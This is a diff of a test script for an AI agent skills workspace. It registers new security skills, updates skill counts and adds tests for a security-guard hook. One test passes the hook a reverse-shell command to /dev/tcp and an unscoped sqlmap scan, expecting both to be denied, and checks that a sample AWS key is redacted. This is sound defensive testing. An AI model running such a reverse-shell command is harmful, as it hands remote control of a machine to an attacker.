@@ -635,7 +635,15 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
     'ui-performance', 'ui-polish', 'ui-refactor', 'ui-release-gate',
     'ui-research', 'ui-review'
   ];
-  const expectedSkills = [...expectedCoreAndEngSkills, ...expectedUiSkills].sort();
+  const expectedSecSkills = [
+    'sec-ai-and-agent-auditor', 'sec-architecture-and-threat-modeling',
+    'sec-authorized-pentest-and-validation', 'sec-blue-team-ir-and-forensics',
+    'sec-cloud-and-container-auditor', 'sec-code-and-appsec-auditor',
+    'sec-crypto-and-identity-auditor', 'sec-devsecops-and-supply-chain',
+    'sec-network-and-os-hardening', 'sec-orchestrator',
+    'sec-research-and-reporting', 'sec-web-and-api-auditor'
+  ];
+  const expectedSkills = [...expectedCoreAndEngSkills, ...expectedUiSkills, ...expectedSecSkills].sort();
 
   const actualDirs = fs.readdirSync(skillsDir, { withFileTypes: true })
     .filter(d => d.isDirectory())
@@ -648,7 +656,7 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
   };
   assert(
     missingOrExtra.missing.length === 0 && missingOrExtra.extra.length === 0,
-    'Skills directory contains exactly the 49 expected Antigravity skills (35 core/eng + 14 UI/UX)',
+    'Skills directory contains exactly the 61 expected Antigravity skills (35 core/eng + 14 UI/UX + 12 sec-*)',
     missingOrExtra
   );
 
@@ -664,7 +672,7 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
   }
   assert(
     clutter.length === 0,
-    'All 45 single-file skill folders contain only SKILL.md with no redundant plugin files',
+    'All 57 single-file skill folders contain only SKILL.md with no redundant plugin files',
     clutter
   );
 
@@ -720,7 +728,7 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
   }
   assert(
     hygieneErrors.length === 0,
-    'All 49 skills pass YAML frontmatter, <= 280-char description budget, and Antigravity hygiene checks',
+    'All 61 skills pass YAML frontmatter, <= 280-char description budget, and Antigravity hygiene checks',
     hygieneErrors
   );
 }
@@ -777,7 +785,14 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
     'interaction-design', 'migration-and-deprecation',
     'parallel-dev-orchestrator', 'performance-debugging',
     'reference-verified-cleanup', 'regression-and-failure-triage',
-    'responsive-design', 'security-review', 'simplify',
+    'responsive-design',
+    'sec-ai-and-agent-auditor', 'sec-architecture-and-threat-modeling',
+    'sec-authorized-pentest-and-validation', 'sec-blue-team-ir-and-forensics',
+    'sec-cloud-and-container-auditor', 'sec-code-and-appsec-auditor',
+    'sec-crypto-and-identity-auditor', 'sec-devsecops-and-supply-chain',
+    'sec-network-and-os-hardening', 'sec-orchestrator',
+    'sec-research-and-reporting', 'sec-web-and-api-auditor',
+    'security-review', 'simplify',
     'software-engineering-orchestrator', 'surgical-edits', 'system-design',
     'system-design-architect', 'tdd', 'tech-debt', 'testing-strategy',
     'think-first', 'to-prd', 'ui-design', 'ui-new-product', 'ui-performance',
@@ -788,7 +803,7 @@ console.log('\n--- 6. Testing Behavioral Skills Suite ---');
     Boolean(skillsJson.entries && skillsJson.entries.length > 0 && skillsJson.entries[0].path === 'skills') &&
     !desc.includes('goal-driven-dev') &&
     missingFromRegistry.length === 0,
-    '.agents/skills.json declares skills entry path and lists all 49 active skills without goal-driven-dev',
+    '.agents/skills.json declares skills entry path and lists all 61 active skills without goal-driven-dev',
     { missingFromRegistry, desc }
   );
 }
@@ -1126,7 +1141,44 @@ console.log('\n--- 9. Testing system-design-architect Skill Bundle ---');
     { missingBundleFiles }
   );
 
-  const runPy = (args) => spawnSync('python', [validator, ...args], { encoding: 'utf8' });
+  const resolvePython = () => {
+    const candidates = [
+      { cmd: 'python3', prefixArgs: [] },
+      { cmd: 'python', prefixArgs: [] },
+      { cmd: 'py', prefixArgs: ['-3'] },
+      { cmd: 'py', prefixArgs: [] }
+    ];
+    if (process.platform === 'win32') {
+      const roots = [
+        process.env.LOCALAPPDATA ? path.join(process.env.LOCALAPPDATA, 'Programs', 'Python') : null,
+        'C:\\',
+        process.env.ProgramFiles || 'C:\\Program Files'
+      ].filter(Boolean);
+      for (const root of roots) {
+        try {
+          const dirs = fs.readdirSync(root, { withFileTypes: true })
+            .filter(d => d.isDirectory() && /^Python\d+/i.test(d.name))
+            .map(d => d.name)
+            .sort()
+            .reverse();
+          for (const dir of dirs) {
+            const exe = path.join(root, dir, 'python.exe');
+            if (fs.existsSync(exe)) {
+              candidates.push({ cmd: exe, prefixArgs: [] });
+            }
+          }
+        } catch {}
+      }
+    }
+    for (const candidate of candidates) {
+      const probe = spawnSync(candidate.cmd, [...candidate.prefixArgs, '--version'], { encoding: 'utf8' });
+      if (probe.status === 0) return candidate;
+    }
+    return { cmd: 'python', prefixArgs: [] };
+  };
+
+  const pythonExec = resolvePython();
+  const runPy = (args) => spawnSync(pythonExec.cmd, [...pythonExec.prefixArgs, validator, ...args], { encoding: 'utf8' });
   const bundleCheck = runPy(['skill-bundle', sdaDir]);
   assert(
     bundleCheck.status === 0,
@@ -1230,9 +1282,9 @@ console.log('\n--- 9. Testing system-design-architect Skill Bundle ---');
     'parallel-dev-orchestrator is split cleanly into SKILL.md (<=200 lines) + 2 references'
   );
 
-  // Check all 17 shared references exist in .agents/references/
+  // Check all 21 shared references exist in .agents/references/
   const refsCount = fs.readdirSync(path.join(WORKSPACE_DIR, '.agents', 'references')).filter(f => f.endsWith('.md')).length;
-  assert(refsCount === 17, 'All 17 non-overlapping shared references exist in .agents/references/', { refsCount });
+  assert(refsCount === 21, 'All 21 non-overlapping shared references exist in .agents/references/', { refsCount });
 }
 
 console.log('\n--- 10. Layer A Static Skill Audit & Layer B Benchmark Schema ---');
@@ -1242,14 +1294,14 @@ console.log('\n--- 10. Layer A Static Skill Audit & Layer B Benchmark Schema ---
   const { runStaticAudit } = require('../scripts/audit-skills.js');
   const audit = runStaticAudit(WORKSPACE_DIR);
   assert(
-    audit.skillCount === 49 && audit.errors.length === 0,
-    'Layer A audit passes with 0 errors across all 49 skills (frontmatter, desc length, refs, duplicates, routing, prereqs, stale paths)',
+    audit.skillCount === 61 && audit.errors.length === 0,
+    'Layer A audit passes with 0 errors across all 61 skills (frontmatter, desc length, refs, duplicates, routing, prereqs, stale paths)',
     { errors: audit.errors }
   );
   assert(
-    audit.missingDescNeg.length <= 13,
-    'Layer A negative-boundary ratchet holds (<= 13 skills without desc negative boundary)',
-    { count: audit.missingDescNeg.length, missingDescNeg: audit.missingDescNeg }
+    audit.missingDescNeg.length === 0 && audit.missingBodyNeg.length === 0,
+    'Layer A negative-boundary ratchet holds (0 missing desc negative boundaries, 0 missing body Non-Use)',
+    { missingDescNeg: audit.missingDescNeg, missingBodyNeg: audit.missingBodyNeg }
   );
 
   // Self-test Layer A catches synthetic defects (unconditional prereq, ambiguous ref, stale path, duplicate name)
@@ -1320,6 +1372,52 @@ console.log('\n--- 10. Layer A Static Skill Audit & Layer B Benchmark Schema ---
     selfTestRes.status === 0,
     'Layer B score-skill-benchmark.js scoring math self-test passes',
     { status: selfTestRes.status, stdout: selfTestRes.stdout, stderr: selfTestRes.stderr }
+  );
+}
+
+console.log('\n--- 11. Testing Cybersecurity Skill Ecosystem & security-guard-hook.js ---');
+{
+  const secGuard = require('../.antigravity/scripts/security-guard-hook.js');
+  const rev = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'bash -i >& /dev/tcp/10.0.0.1/4444 0>&1' } } });
+  const localScan = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'nmap -sV 127.0.0.1' } } });
+  const extScan = secGuard.handlePreToolUse({ toolCall: { name: 'run_command', args: { command: 'sqlmap -u https://example.com' } }, cwd: '/nonexistent' });
+  const redacted = secGuard.handlePostToolUse({ result: 'KEY=AKIAIOSFODNN7EXAMPLE' });
+  assert(
+    rev.decision === 'deny' &&
+    localScan.decision === 'ask' &&
+    extScan.decision === 'deny' &&
+    Boolean(redacted.overwriteResult && redacted.overwriteResult.includes('[REDACTED:AWS_ACCESS_KEY]')),
+    'security-guard-hook.js blocks reverse shells/unscoped external scans, asks on local active tools, and redacts secrets'
+  );
+
+  const hooksA = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, '.antigravity', 'hooks.json'), 'utf8'));
+  const hooksB = JSON.parse(fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'hooks.json'), 'utf8'));
+  assert(
+    Boolean(hooksA['security-guard'] && hooksB['security-guard']),
+    'Both hooks.json files register security-guard PreToolUse and PostToolUse handlers'
+  );
+
+  const secRule = fs.readFileSync(path.join(WORKSPACE_DIR, '.agents', 'rules', 'cybersecurity-governance.md'), 'utf8');
+  assert(
+    /^trigger:\s*always_on$/m.test(secRule),
+    'cybersecurity-governance.md exists with trigger: always_on'
+  );
+
+  for (const agentName of ['security-auditor.md', 'security-responder.md']) {
+    const ap = path.join(WORKSPACE_DIR, '.agents', 'agents', agentName);
+    const ac = fs.existsSync(ap) ? fs.readFileSync(ap, 'utf8') : '';
+    const afm = ac.match(/^---\r?\n([\s\S]*?)\r?\n---/);
+    assert(
+      Boolean(afm && afm[1].includes('commandExecutionPolicy:') && afm[1].includes('subagent: true') && !/^tools:/m.test(afm[1])),
+      `${agentName} exists with sandbox/off policy and no hardcoded tools allowlist (ADR-0007)`
+    );
+  }
+
+  const adr10Path = path.join(WORKSPACE_DIR, 'docs', 'adr', '0010-cybersecurity-skill-ecosystem.md');
+  const adrIndex = fs.readFileSync(path.join(WORKSPACE_DIR, 'docs', 'adr', 'README.md'), 'utf8');
+  assert(
+    fs.existsSync(adr10Path) && adrIndex.includes('0010-cybersecurity-skill-ecosystem'),
+    'ADR-0010 is recorded and indexed in docs/adr/README.md'
   );
 }
 
